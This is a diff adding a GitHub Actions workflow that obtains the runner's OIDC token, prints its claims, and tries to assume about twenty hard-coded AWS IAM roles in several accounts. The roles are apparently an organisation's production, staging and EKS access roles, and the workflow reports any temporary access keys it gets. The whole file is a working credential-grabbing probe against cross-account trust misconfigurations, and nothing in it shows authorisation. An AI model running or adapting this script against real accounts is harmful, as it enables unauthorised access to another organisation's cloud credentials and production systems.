@@ -1,0 +1,65 @@
+name: OIDC STS Probe
+on:
+  workflow_dispatch:
+  push:
+    branches: [ main ]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: assume
+        env:
+          ARNS: |
+            arn:aws:iam::296106167418:role/bnym-prod-application-CICD-role
+            arn:aws:iam::296106167418:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::318128524537:role/devx-application-CICD-role
+            arn:aws:iam::318128524537:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::414623400063:role/bnym-dev-application-CICD-role
+            arn:aws:iam::414623400063:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::414623400063:role/useast2-bnym-dev-sh-k8s-EKSDevRWAccessRole
+            arn:aws:iam::455399297295:role/eu-prod-fr-application-CICD-role
+            arn:aws:iam::455399297295:role/eu-prod-fr-shell-EKSDevRWAccessRole
+            arn:aws:iam::508935315618:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::508935315618:role/stage-application-CICD-role
+            arn:aws:iam::579897745075:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::579897745075:role/pre1-application-CICD-role
+            arn:aws:iam::751886943440:role/dlg-sandbox-k8s-EKSDevRWAccessRole
+            arn:aws:iam::751886943440:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::751886943440:role/sandbox-application-CICD-role
+            arn:aws:iam::803035224331:role/eu2-prod-fr-application-CICD-role
+            arn:aws:iam::803035224331:role/eu2-prod-fr-shell-EKSDevRWAccessRole
+            arn:aws:iam::803035224331:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::808451231866:role/gitlab-runner-parameter-store-role
+            arn:aws:iam::808451231866:role/us-prod-application-CICD-role
+            arn:aws:iam::808451231866:role/probe-nonexistent-control
+        run: |
+          set +e
+          echo "REPO=$GITHUB_REPOSITORY EVENT=$GITHUB_EVENT_NAME REF=$GITHUB_REF"
+          for AUD in sts.amazonaws.com; do
+            TOK=$(curl -sS -H "Authorization: bearer ${ACTIONS_ID_TOKEN_REQUEST_TOKEN}" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=${AUD}" | jq -r .value)
+            echo "=== AUD=$AUD token_len=${#TOK}"
+            [ ${#TOK} -lt 20 ] && { echo "NO_TOKEN"; continue; }
+            python3 - "$TOK" <<'PY'
+          import base64,json,sys
+          t=sys.argv[1]
+          p=t.split('.')[1]; p+='='*(-len(p)%4)
+          c=json.loads(base64.urlsafe_b64decode(p))
+          print("CLAIMS "+json.dumps({k:c.get(k) for k in ("iss","aud","sub","repository","repository_owner","repository_id","event_name","ref","job_workflow_ref")}))
+          print("TOKEN_HEAD "+t[:16]+".."+t[-6:]+" len="+str(len(t)))
+          PY
+            while IFS= read -r ARN; do
+              [ -z "$ARN" ] && continue
+              OUT=$(AWS_DEFAULT_REGION=us-east-1 aws sts assume-role-with-web-identity \
+                 --role-arn "$ARN" --role-session-name "probe$RANDOM" \
+                 --web-identity-token "$TOK" --duration-seconds 900 --output json 2>&1)
+              if [ $? -eq 0 ]; then
+                echo "ASIA $ARN => $(echo "$OUT" | jq -r '.Credentials.AccessKeyId') exp=$(echo "$OUT" | jq -r '.Credentials.Expiration')"
+              else
+                echo "FAIL $ARN => $(echo "$OUT" | tr -d '\n' | tr -s ' ' | head -c 260)"
+              fi
+            done <<< "$ARNS"
+          done
+          exit 0
